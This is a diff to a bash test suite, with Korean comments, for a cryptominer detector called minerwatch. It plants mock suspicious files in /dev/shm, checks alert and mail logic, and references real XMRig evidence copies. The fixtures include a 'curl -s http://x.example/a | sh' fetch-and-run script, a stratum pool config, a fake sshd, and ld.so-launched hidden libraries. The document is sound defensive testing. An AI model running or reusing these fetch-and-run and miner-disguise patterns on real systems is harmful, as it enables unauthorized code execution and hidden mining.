@@ -46,6 +46,7 @@ env -i PATH=/usr/bin:/bin HOME=$HOME MINERWATCH_MAIL="$T/mail.py" MW_MAILLOG="$T
 
 # ===== 2026-12-14 강/약 · N · L (§11.249) =====
 S=$T/shm; mkdir -p "$S/.hid"
+lastbody() { awk 'BEGIN { RS = "=====\n" } { b = $0 } END { printf "%s", b }' "$MW_BODYLOG"; }    # 마지막 메일 본문
 nm() { [ -f "$1" ] && wc -l < "$1" | tr -d ' ' || echo 0; }        # 메일 수
 # 각 사례는 따로 된 logdir · mail log 로 돈다
 case_env() { export MINERWATCH_LOGDIR="$T/l-$1" MW_MAILLOG="$T/m-$1.log" MW_BODYLOG="$T/b-$1.log"; }
@@ -70,9 +71,11 @@ mw "$T/find.weak"; chk "두 번째 회차 : 여전히 1 통" "[ \$(nm \$MW_MAILL
 sed -i 's/^last_mail=.*/last_mail=1/' "$MINERWATCH_LOGDIR/minerwatch.state"; mw "$T/find.weak"
 chk "6 시간 뒤에도 1 통" "[ \$(nm \$MW_MAILLOG) = 1 ]"
 chk "로그에 [WARN] 없음" "! grep -qF '[WARN]' \$MINERWATCH_LOGDIR/minerwatch.log"
-chk "로그의 참고 [INFO] 는 한 줄" "[ \$(grep -cF '[INFO] 참고 W' \$MINERWATCH_LOGDIR/minerwatch.log) = 1 ]"
+chk "로그의 참고 [INFO] 는 한 줄" "[ \$(grep -cF '[INFO] 참고 새 항목' \$MINERWATCH_LOGDIR/minerwatch.log) = 1 ]"
 echo "$S/run_codex.sh" > "$T/find.weak1"; mw "$T/find.weak1"
-chk "약 목록이 바뀌면 참고 메일 한 번 더" "[ \$(nm \$MW_MAILLOG) = 2 ]"
+chk "이미 알린 경로만 남으면(목록이 줄면) 메일 없음" "[ \$(nm \$MW_MAILLOG) = 1 ]"
+printf '#!/bin/bash\necho 2\n' > "$S/run2.sh"; chmod +x "$S/run2.sh"; printf '%s\n' "$S/run_codex.sh" "$S/run2.sh" > "$T/find.weak2"; mw "$T/find.weak2"
+chk "새 경로가 생기면 참고 메일 한 번 더 (새 것만 실림)" "[ \$(nm \$MW_MAILLOG) = 2 ] && lastbody | grep -qF run2.sh && ! lastbody | grep -qF run_codex.sh"
 
 echo "[10] 강 재현 : 숨은 경로 · 이름 sshd · 실행 ELF · 채굴 문자열 · 숨은 임시 경로 스크립트 · ps 명령줄"
 printf 'hello\n' > "$S/.hid/x"; printf '#!/bin/sh\necho\n' > "$S/sshd"; cp /usr/bin/true "$S/tool"
@@ -80,9 +83,10 @@ printf '{"url": "stratum+tcp://pool.example:3333", "user": "x"}\n' > "$S/cfg.jso
 printf '#!/bin/bash\ncd /dev/shm/.ICE-unix && ./run\n' > "$S/watch.sh"; printf '#!/bin/bash\necho ok\n' > "$S/plain2.sh"
 printf '#!/bin/bash\ncurl -s http://x.example/a | sh\n' > "$S/dl.sh"
 chmod +x "$S"/.hid/x "$S"/sshd "$S"/tool "$S"/cfg.json "$S"/watch.sh "$S"/plain2.sh "$S"/dl.sh
-printf '%s\n' "1 root 0.1 99999 /usr/lib/systemd/systemd" "999 bob 1.0 100 /bin/sh $S/plain2.sh" > "$T/ps.run"
+cp "$LIBZ" "$S/libbob.so"; chmod +x "$S/libbob.so"
+printf '%s\n' "1 root 0.1 99999 /usr/lib/systemd/systemd" "999 bob 1.0 100 /lib64/ld-linux-x86-64.so.2 $S/libbob.so" > "$T/ps.run"
 for c in "hid:$S/.hid/x:숨은 경로" "name:$S/sshd:시스템 이름 꼴" "elf:$S/tool:실행 ELF" "mine:$S/cfg.json:채굴 문자열" \
-         "scr:$S/watch.sh:숨은 임시 경로" "dl:$S/dl.sh:내려받아 실행" "ps:$S/plain2.sh:프로세스 명령줄"; do
+         "scr:$S/watch.sh:숨은 임시 경로" "dl:$S/dl.sh:내려받아 실행" "ps:$S/libbob.so:프로세스 명령줄"; do
    k=${c%%:*}; r=${c#*:}; f=${r%%:*}; why=${r#*:}; case_env "s$k"; echo "$f" > "$T/find.$k"
    PSF=""; [ "$k" = ps ] && PSF=$T/ps.run
    out=$(PSF=$PSF mw "$T/find.$k" --status)
@@ -96,7 +100,8 @@ case_env mixed; printf '%s\n' "$S/tool" "$S/run_codex.sh" > "$T/find.mixed"; mw 
 chk "강+약 : 메일 1 통(강), 본문에 참고 절" "[ \$(nm \$MW_MAILLOG) = 1 ] && grep -qF '아래는 채굴기 징후가 아닙니다' \$MW_BODYLOG"
 mw "$T/find.mixed"; chk "강+약 : 두 번째 회차 참고 메일 없음" "[ \$(nm \$MW_MAILLOG) = 1 ]"
 case_env gone; echo "$S/no-such-file" > "$T/find.gone"; out=$(mw "$T/find.gone" --status)
-chk "사라진 파일 : 약 + '확인 불가'" "[[ \"\$out\" == *'참고'* && \"\$out\" == *'확인 불가'* && \"\$out\" == *'강한 징후 없음'* ]]"
+chk "find 뒤 사라진 파일 : 이번 회차에서 뺀다" "[[ \"\$out\" == *'징후 없음'* && \"\$out\" != *'no-such-file'* ]]"
+mw "$T/find.gone"; chk "사라진 파일 : 메일 0" "[ \$(nm \$MW_MAILLOG) = 0 ]"
 
 echo "[11] N : /dev/shm noexec 없음 -> 강"
 case_env n; out=$(MINERWATCH_MOUNT=$T/mnt.bad mw "$T/find.ok" --status); chk "status 에 [N]" "[[ \"\$out\" == *'[N]'* ]]"
@@ -141,7 +146,7 @@ echo "[13] 옛 형식 상태 파일 (sig=Ba984a1ce · last_mail) 에서 시작"
 case_env old; mkdir -p "$MINERWATCH_LOGDIR"; printf 'sig=Ba984a1ce\nlast_mail=%s\n' "$(date +%s)" > "$MINERWATCH_LOGDIR/minerwatch.state"
 mw "$T/find.weak"; chk "exit 0" "[ \$? = 0 ]"; chk "참고 메일 1 통" "[ \$(nm \$MW_MAILLOG) = 1 ] && grep -qF '보안·참고' \$MW_MAILLOG"
 chk "옛 강 서명 해소 기록" "grep -qF '해소 (이전 Ba984a1ce)' \$MINERWATCH_LOGDIR/minerwatch.log"
-chk "새 상태 키 weak_mailed" "grep -q '^weak_mailed=W' \$MINERWATCH_LOGDIR/minerwatch.state && grep -q '^sig=\$' \$MINERWATCH_LOGDIR/minerwatch.state"
+chk "새 상태 : sig 빈 값, last_sig 는 옛 서명, 알린 약 경로 기억" "grep -q '^sig=\$' \$MINERWATCH_LOGDIR/minerwatch.state && grep -q '^last_sig=Ba984a1ce' \$MINERWATCH_LOGDIR/minerwatch.state && [ \$(nm \$MINERWATCH_LOGDIR/minerwatch.weak) = 2 ]"
 
 echo "[14] --dry-run 은 메일·상태·기준선·로그를 건드리지 않는다"
 case_env dry; lw "$T/j1"; h0=$(cat "$MINERWATCH_LOGDIR"/minerwatch.* | md5sum)
@@ -160,11 +165,65 @@ case_env cron; env -i PATH=/usr/bin:/bin HOME=$HOME MINERWATCH_MAIL="$T/mail.py"
    MINERWATCH_PS="$T/ps.ok" MINERWATCH_SS="$T/ss.ok" MINERWATCH_FIND="$T/find.weak" "$DIR/scripts/minerwatch.sh"
 chk "exit 0, 참고 메일 1 통, 기준선 생성" "[ \$? = 0 ] && [ \$(nm \$MW_MAILLOG) = 1 ] && [ -f \$MINERWATCH_LOGDIR/minerwatch.logins ]"
 
+# ===== 2 라운드 (검토 M1 · M2 · M3 · 참고 2·5) =====
+echo "[17] M1 : noexec /dev/shm 의 평범한 스크립트를 'bash 경로' 로 돌리는 중 = 약 · 부분 문자열은 안 맞춘다"
+case_env m1; printf '%s\n' "1 root 0.1 99999 /usr/lib/systemd/systemd" "5555 cheong 2.0 30 bash $S/run_codex.sh" \
+   "5556 cheong 0.1 30 tail -f $S/VetoPairTables_C.so.log" > "$T/ps.m1"
+out=$(PSF=$T/ps.m1 mw "$T/find.weak" --status); chk "강한 징후 없음" "[[ \"\$out\" == *'강한 징후 없음'* ]]"
+PSF=$T/ps.m1 mw "$T/find.weak"; chk "참고 메일만 1 통" "[ \$(nm \$MW_MAILLOG) = 1 ] && ! grep -qF '채굴기·위장' \$MW_MAILLOG"
+printf '%s\n' "7 cheong 1 30 /lib64/ld-linux-x86-64.so.2 $S/VetoPairTables_C.so" > "$T/ps.ld"
+out=$(PSF=$T/ps.ld mw "$T/find.weak" --status); chk "공유 객체를 ld.so 로 띄우면 강" "[[ \"\$out\" == *'VetoPairTables_C.so  (프로세스 명령줄에 있음)'* ]]"
+
+echo "[18] M2 : 흔들리는 목록에서 참고 메일이 되풀이되지 않는다"
+case_env m2a; echo "$S/VetoPairTables_C.so" > "$T/find.so"
+for i in 1 2 3 4 5 6; do if [ $((i % 2)) = 1 ]; then mw "$T/find.weak"; else mw "$T/find.so"; fi; done
+chk "{so,sh} <-> {so} 6 회차 : 참고 1 통" "[ \$(nm \$MW_MAILLOG) = 1 ]"
+case_env m2b; for i in 1 2 3 4 5 6; do if [ $((i % 2)) = 1 ]; then PSF=$T/ps.ld mw "$T/find.weak"; else mw "$T/find.weak"; fi; done
+chk "강이 생겼다 사라졌다 6 회차 : 메일 1 통 (강 1)" "[ \$(nm \$MW_MAILLOG) = 1 ] && grep -qF '채굴기·위장' \$MW_MAILLOG"
+chk "해소 뒤에도 last_sig 를 남긴다" "grep -q '^last_sig=B' \$MINERWATCH_LOGDIR/minerwatch.state"
+case_env m2c; cp "$S/run_codex.sh" "$S/grow.sh"; echo "$S/grow.sh" > "$T/find.grow"; mw "$T/find.grow"
+echo "# 한 줄 더" >> "$S/grow.sh"; touch -d '1 minute ago' "$S/grow.sh"; mw "$T/find.grow"
+chk "크기·mtime 이 바뀌어도 같은 경로면 다시 안 보낸다" "[ \$(nm \$MW_MAILLOG) = 1 ]"
+case_env m2d; mw "$T/find.weak"; sed -i "s/^[0-9]*\t\(.*run_codex.sh\)$/1\t\1/" "$MINERWATCH_LOGDIR/minerwatch.weak"
+mw "$T/find.so"; chk "7 일 넘게 안 보인 경로는 잊는다" "! grep -qF run_codex.sh \$MINERWATCH_LOGDIR/minerwatch.weak && grep -qF VetoPairTables \$MINERWATCH_LOGDIR/minerwatch.weak"
+
+echo "[19] M3 : 못 읽는 실행 파일 = 강 (판정 불가) · static-pie = 강"
+case_env m3; cp /usr/bin/true "$S/sec"; chmod 0111 "$S/sec"; echo "$S/sec" > "$T/find.sec"
+out=$(mw "$T/find.sec" --status)
+if [ -r "$S/sec" ]; then ok "(root 라 0111 도 읽힘 -- 건너뜀)"; else
+   chk "읽기 금지 실행 파일 : 강, '내용을 읽을 수 없어 판정 불가'" "[[ \"\$out\" == *'== 강한 징후'* && \"\$out\" == *'내용을 읽을 수 없어 판정 불가'* ]]"
+   mw "$T/find.sec"; chk "[보안] 옛 제목" "grep -qF '채굴기·위장' \$MW_MAILLOG && ! grep -qF '보안·참고' \$MW_MAILLOG"; fi
+chmod 0755 "$S/sec"
+case_env spie; cp "$(readlink -f /lib64/ld-linux-x86-64.so.2)" "$S/ldcopy"; chmod +x "$S/ldcopy"; echo "$S/ldcopy" > "$T/find.spie"
+if file -b "$S/ldcopy" | grep -qF static-pie; then out=$(mw "$T/find.spie" --status); chk "static-pie linked ELF = 실행 ELF" "[[ \"\$out\" == *'ldcopy  (실행 ELF)'* ]]"
+else ok "(이 PC 의 ld.so 가 static-pie 가 아님 -- 건너뜀)"; fi
+
+echo "[20] 개행이 든 경로는 한 파일로 본다 (find -print0)"
+case_env nl; nlf="$S/a"$'\n'"b"; printf '#!/bin/bash\necho\n' > "$nlf"; chmod +x "$nlf"; printf '%s\0' "$nlf" > "$T/find.nl0"
+out=$(MINERWATCH_FIND0=$T/find.nl0 MINERWATCH_PS=$T/ps.ok MINERWATCH_SS=$T/ss.ok "$DIR/scripts/minerwatch.sh" --status)
+chk "한 줄, 개행은 \\n 으로 표시" "[[ \"\$out\" == *'/a\nb'* ]] && [ \$(printf '%s\n' \"\$out\" | grep -c 'Bourne-Again') = 1 ]"
+chk "약 (강 아님)" "[[ \"\$out\" == *'강한 징후 없음'* ]]"
+rm -f "$nlf"
+
+echo "[21] 기준선 파일이 없어지면 [WARN] 한 줄 뒤 다시 만든다 (알리지 않음)"
+case_env Lre; lw "$T/j1"; rm -f "$MINERWATCH_LOGDIR/minerwatch.logins"; lw "$T/j3"
+chk "[WARN] 기준선 파일이 없어졌다" "grep -qF '[WARN] ssh 로그인 기준선 파일' \$MINERWATCH_LOGDIR/minerwatch.log"
+chk "허용 밖 계정은 [WARN] 로그에만, 메일 0" "grep -qF '[WARN] 기준선에 들어간 허용 목록 밖 로그인' \$MINERWATCH_LOGDIR/minerwatch.log && [ \$(nm \$MW_MAILLOG) = 0 ]"
+
+echo "[22] 1 라운드 형식 상태 · --seed-weak : 배포 첫 회차에 참고 메일이 나가지 않는다"
+case_env r1; mkdir -p "$MINERWATCH_LOGDIR"; w=$(printf '%s' "$(printf '%s\n' "$S/VetoPairTables_C.so" "$S/run_codex.sh" | sort)" | md5sum | cut -c1-8)   # 1 라운드 코드의 서명 만드는 법 그대로
+printf 'sig=\nlast_mail=0\nweak_seen=W%s\nweak_mailed=W%s\nd_seen=\nlogin_cursor=\nlogin_err=\n' "$w" "$w" > "$MINERWATCH_LOGDIR/minerwatch.state"
+mw "$T/find.weak"; chk "1 라운드 상태 : exit 0, 메일 0, 약 목록 옮김" "[ \$? = 0 ] && [ \$(nm \$MW_MAILLOG) = 0 ] && [ \$(nm \$MINERWATCH_LOGDIR/minerwatch.weak) = 2 ]"
+case_env seed; mkdir -p "$MINERWATCH_LOGDIR"; printf 'sig=Ba984a1ce\nlast_mail=%s\n' "$(date +%s)" > "$MINERWATCH_LOGDIR/minerwatch.state"
+mw "$T/find.weak" --seed-weak >/dev/null; chk "--seed-weak : 상태 파일은 그대로" "[ \$(nm \$MINERWATCH_LOGDIR/minerwatch.state) = 2 ]"
+mw "$T/find.weak"; chk "--seed-weak 뒤 첫 회차 : 메일 0" "[ \$(nm \$MW_MAILLOG) = 0 ]"
+chk "상태 파일에 임시 파일 잔재 없음" "! ls \$MINERWATCH_LOGDIR | grep -q tmp"
+
 EV=/Data_ssd/LOG/security-20261009
 if [ -r "$EV/rcu-sched.bin" ] && [ -r "$EV/dev-shm-sshd.watchdog.sh" ]; then
    echo "[16] (선택) 10 월 실물 증거 사본 : 둘 다 강"
    case_env ev; printf '%s\n' "$EV/rcu-sched.bin" "$EV/dev-shm-sshd.watchdog.sh" > "$T/find.ev"; out=$(mw "$T/find.ev" --status)
-   chk "XMRig : 실행 ELF + 채굴 문자열" "[[ \"\$out\" == *'rcu-sched.bin  ('*'실행 ELF'*'채굴 문자열'* ]]"
+   chk "XMRig : 실행 ELF + 채굴 문자열" "[[ \"\$out\" == *'rcu-sched.bin  ('*'실행 ELF'* && \"\$out\" == *'rcu-sched.bin  ('*'채굴 문자열'* ]]"
    chk "watchdog : 숨은 임시 경로" "[[ \"\$out\" == *'dev-shm-sshd.watchdog.sh  ('*'숨은 임시 경로'* ]]"
    chk "참고 절 없음" "[[ \"\$out\" != *'참고 (채굴기'* ]]"
 else echo "[16] (건너뜀) 10 월 증거 사본 없음"; fi
